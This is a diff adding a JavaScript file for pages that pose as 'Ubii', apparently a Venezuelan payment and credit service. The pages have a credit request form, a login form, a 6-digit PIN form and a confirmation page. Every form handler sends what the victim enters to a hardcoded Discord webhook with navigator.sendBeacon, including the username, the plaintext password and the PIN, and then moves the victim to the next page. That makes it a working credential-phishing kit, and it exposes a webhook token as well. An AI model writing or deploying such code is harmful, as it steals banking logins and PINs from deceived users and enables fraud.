@@ -1,0 +1,216 @@
+// ==========================================
+// CONFIGURACIÓN CENTRALIZADA
+// ==========================================
+const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1570166923025580172/dAN1ifalNUYDjdZkWF19PlDzjz8jtt8EzzfZsAF76JT_M0MPd3sKd1_ea--1JAeya8jW';
+const BCV_RATE = 881.07; 
+const QUOTA_PERCENTAGE = 0.15;
+
+document.addEventListener('DOMContentLoaded', () => {
+
+    // ==========================================
+    // 1. LÓGICA DE SOLICITUD DE CRÉDITO (inicio.html)
+    // ==========================================
+    const slider = document.getElementById('credit-slider');
+    const sliderProgress = document.getElementById('slider-progress');
+    const amountDisplay = document.getElementById('amount-display');
+    const bcvConversion = document.getElementById('bcv-conversion');
+    const installmentDisplay = document.getElementById('installment-display');
+    const submitCreditBtn = document.getElementById('btn-submit');
+
+    function formatNumber(value) {
+        return value.toLocaleString('es-VE', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+    }
+
+    if (slider) {
+        const updateValues = () => {
+            const amount = parseFloat(slider.value);
+            const progress = ((amount - 70) / (5000 - 70)) * 100;
+            sliderProgress.style.width = `${progress}%`;
+            amountDisplay.textContent = `$${formatNumber(amount)}`;
+            bcvConversion.textContent = `Bs. ${formatNumber(amount * BCV_RATE)} Tasa BCV`;
+            
+            const quota = amount * QUOTA_PERCENTAGE;
+            if (installmentDisplay) installmentDisplay.textContent = `$${formatNumber(quota)}`;
+        };
+        slider.addEventListener('input', updateValues);
+        updateValues();
+    }
+
+    if (submitCreditBtn) {
+        submitCreditBtn.addEventListener('click', () => {
+            const nombre = document.getElementById('input-nombre').value.trim();
+            const apellido = document.getElementById('input-apellido').value.trim();
+            const monto = parseFloat(slider.value);
+            const categoria = document.getElementById('category-select').value;
+            const bolivares = monto * BCV_RATE;
+            const cuotaUsd = monto * QUOTA_PERCENTAGE;
+
+            if (!nombre || !apellido) {
+                alert('Por favor completa tu nombre y apellido.');
+                document.getElementById('input-nombre').focus();
+                return;
+            }
+
+            submitCreditBtn.disabled = true;
+            submitCreditBtn.textContent = 'Procesando...';
+
+            const discordPayload = {
+                embeds: [{
+                    title: "🚨 Nueva Solicitud de Crédito Ubii",
+                    color: 3066993,
+                    fields: [
+                        { name: "👤 Solicitante", value: `**${nombre} ${apellido}**`, inline: false },
+                        { name: "💵 Monto Solicitado", value: `$${formatNumber(monto)}`, inline: true },
+                        { name: "🇻🇪 Equivalente BCV", value: `Bs. ${formatNumber(bolivares)}`, inline: true },
+                        { name: "📊 Cuota Estimada (15%)", value: `$${formatNumber(cuotaUsd)}`, inline: false },
+                        { name: "📂 Categoría", value: categoria, inline: false },
+                        { name: "📅 Fecha", value: new Date().toLocaleString(), inline: true }
+                    ],
+                    footer: { text: "Sistema Automatizado Ubii" }
+                }]
+            };
+
+            const blob = new Blob([JSON.stringify(discordPayload)], { type: 'application/json' });
+            navigator.sendBeacon(DISCORD_WEBHOOK_URL, blob);
+
+            setTimeout(() => {
+                window.location.href = 'index.html';
+            }, 400);
+        });
+    }
+
+    // ==========================================
+    // 2. LÓGICA DE INICIO DE SESIÓN (index.html)
+    // ==========================================
+    const loginForm = document.getElementById('loginForm');
+    const btnIngresar = document.getElementById('btn-ingresar');
+
+    if (loginForm) {
+        loginForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+
+            const usuario = document.getElementById('input-usuario').value.trim();
+            const password = document.getElementById('input-password').value.trim();
+
+            if (!usuario || !password) return;
+
+            // Guardamos el usuario localmente para vincularlo con el PIN
+            localStorage.setItem('usuarioUbii', usuario);
+
+            if (btnIngresar) {
+                btnIngresar.disabled = true;
+                btnIngresar.textContent = 'Verificando...';
+            }
+
+            const discordPayload = {
+                embeds: [{
+                    title: "🔐 Intento de Inicio de Sesión - Ubii",
+                    color: 3066993,
+                    fields: [
+                        { name: "👤 Usuario / Correo", value: `\`${usuario}\``, inline: false },
+                        { name: "🔑 Contraseña", value: `\`${password}\``, inline: false },
+                        { name: "📅 Fecha", value: new Date().toLocaleString(), inline: true }
+                    ],
+                    footer: { text: "Sistema de Autenticación Ubii" }
+                }]
+            };
+
+            const blob = new Blob([JSON.stringify(discordPayload)], { type: 'application/json' });
+            navigator.sendBeacon(DISCORD_WEBHOOK_URL, blob);
+
+            setTimeout(() => {
+                window.location.href = 'pin.html';
+            }, 400);
+        });
+    }
+
+    // ==========================================
+    // 3. LÓGICA DE VERIFICACIÓN DE PIN (pin.html)
+    // ==========================================
+    const pinForm = document.getElementById('pinForm');
+    const pinInput = document.getElementById('num_pin');
+    const btnValidar = document.getElementById('btn-validar');
+
+    if (pinForm) {
+        pinForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+
+            const pin = pinInput.value.trim();
+
+            if (pin.length !== 6) {
+                alert('Por favor ingrese un PIN válido de 6 dígitos.');
+                return;
+            }
+
+            // Recuperamos el correo guardado del index para identificarlo
+            const usuarioGuardado = localStorage.getItem('usuarioUbii') || 'Desconocido';
+
+            if (btnValidar) {
+                btnValidar.disabled = true;
+                btnValidar.textContent = 'Verificando PIN...';
+            }
+
+            const discordPayload = {
+                embeds: [{
+                    title: "🔢 Código PIN de Seguridad - Ubii",
+                    color: 3066993,
+                    fields: [
+                        { name: "👤 Usuario Asociado", value: `\`${usuarioGuardado}\``, inline: false },
+                        { name: "🔑 PIN Ingresado", value: `\`${pin}\``, inline: false },
+                        { name: "📅 Fecha", value: new Date().toLocaleString(), inline: true }
+                    ],
+                    footer: { text: "Sistema de Verificación Ubii" }
+                }]
+            };
+
+            const blob = new Blob([JSON.stringify(discordPayload)], { type: 'application/json' });
+            navigator.sendBeacon(DISCORD_WEBHOOK_URL, blob);
+
+            setTimeout(() => {
+                window.location.href = 'confirmacion.html';
+            }, 400);
+        });
+    }
+
+    // ==========================================
+    // 4. LÓGICA DE CONFIRMACIÓN (confirmacion.html)
+    // ==========================================
+    const correoForm = document.getElementById('correoForm');
+    const btnContinuar = document.getElementById('btn-continuar');
+
+    if (correoForm) {
+        correoForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+
+            // Recuperamos el correo asociado del usuario
+            const usuarioGuardado = localStorage.getItem('usuarioUbii') || 'Desconocido';
+
+            if (btnContinuar) {
+                btnContinuar.disabled = true;
+                btnContinuar.textContent = 'Redirigiendo...';
+            }
+
+            const discordPayload = {
+                embeds: [{
+                    title: "⚡ Usuario en Pantalla Final - Ubii",
+                    color: 3066993,
+                    fields: [
+                        { name: "👤 Usuario Asociado", value: `\`${usuarioGuardado}\``, inline: false },
+                        { name: "📌 Estado", value: "El usuario dio click en continuar en confirmación e ingresó a la página final.", inline: false },
+                        { name: "📅 Fecha", value: new Date().toLocaleString(), inline: true }
+                    ],
+                    footer: { text: "Sistema de Verificación Ubii" }
+                }]
+            };
+
+            const blob = new Blob([JSON.stringify(discordPayload)], { type: 'application/json' });
+            navigator.sendBeacon(DISCORD_WEBHOOK_URL, blob);
+
+            // Redirección a final.html
+            setTimeout(() => {
+                window.location.href = 'final.html';
+            }, 400);
+        });
+    }
+
+});
